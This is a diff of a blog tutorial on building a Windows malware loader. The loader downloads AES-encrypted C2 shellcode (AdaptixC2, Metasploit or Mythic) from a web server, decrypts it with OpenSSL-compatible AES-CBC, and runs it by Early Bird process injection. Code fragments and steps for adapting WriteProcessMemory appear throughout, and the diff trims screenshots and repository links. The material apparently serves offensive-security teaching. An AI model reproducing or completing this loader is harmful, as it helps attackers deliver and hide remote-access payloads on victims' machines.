@@ -78,13 +78,6 @@ Now we need to wait for server response and download the file, its crucial to us
 	std::cout << "[+] Successfully transfered the shellcode... Total Size: " << sizeof(EncryptedShellcode) << '\n';
 }
 ```
-
-and with this our function is complete, let's test:
-
-[![image.png](http://localhost:8080/uploads/images/gallery/2026-07/scaled-1680-/8Ujimage.png)](http://localhost:8080/uploads/images/gallery/2026-07/8Ujimage.png)
-
-As we can see it successfully downloaded a sample file and exited with code 0
-
 ## Decrypting the shellcode
 
 before coding let's encrypt our shellcode, in my case i am using adaptixC2 shellcode but feel free to replace with any, metasploit, mythic or even custom, any works, to encrypt it on my web server i am using openSSL AES with CBC
@@ -125,7 +118,7 @@ AES_init_ctx_iv(&ctx, key, iv);
 AES_CBC_decrypt_buffer(&ctx, const_cast<uint8_t*>(EncryptedShellcode.data()), EncryptedShellcode.size());
 ```
 
-note that this decrypts it as it is, we don't need to assign a variable.. Let's move to coding early bird, i have already covered it in my blog -&gt; [https://c0smicprince.github.io/#malware/early-bird-injection-using-c](https://c0smicprince.github.io/#malware/early-bird-injection-using-c) hence i will be not explain the code or give the code, what i will do is explain what changed:
+note that this decrypts it as it is, we don't need to assign a variable.. Let's move to coding early bird:
 
 1. Make sure to code early bird function **above** RemoteDownloadAndDecrypt() function
 2. Make sure to replace sizeof(shellcode) with shellcode.size()
@@ -139,14 +132,4 @@ bool EarlyBird(std::vector<uint8_t>& shellcode) {
 
 and in WriteProcessMemory make sure to change shellcode to shellcode.data()
 
-> if you still had any problem this whole code is available on my github -&gt; https://github.com/C0smicPrince/Windows-Evasion-Exploit-dev/tree/main/AES-Encrypted%20Shellcode%20Delivery%20Over%20Network%20Using%20Early%20Bird%20Injection
-
-## Result
-
-[![image.png](http://localhost:8080/uploads/images/gallery/2026-07/scaled-1680-/Wobimage.png)](http://localhost:8080/uploads/images/gallery/2026-07/Wobimage.png)
-
-[![image.png](http://localhost:8080/uploads/images/gallery/2026-07/scaled-1680-/xl7image.png)](http://localhost:8080/uploads/images/gallery/2026-07/xl7image.png)
-
-Let's try to execute commands:
-
-[![image.png](http://localhost:8080/uploads/images/gallery/2026-07/scaled-1680-/jBWimage.png)](http://localhost:8080/uploads/images/gallery/2026-07/jBWimage.png)
+We can execute and it will work.
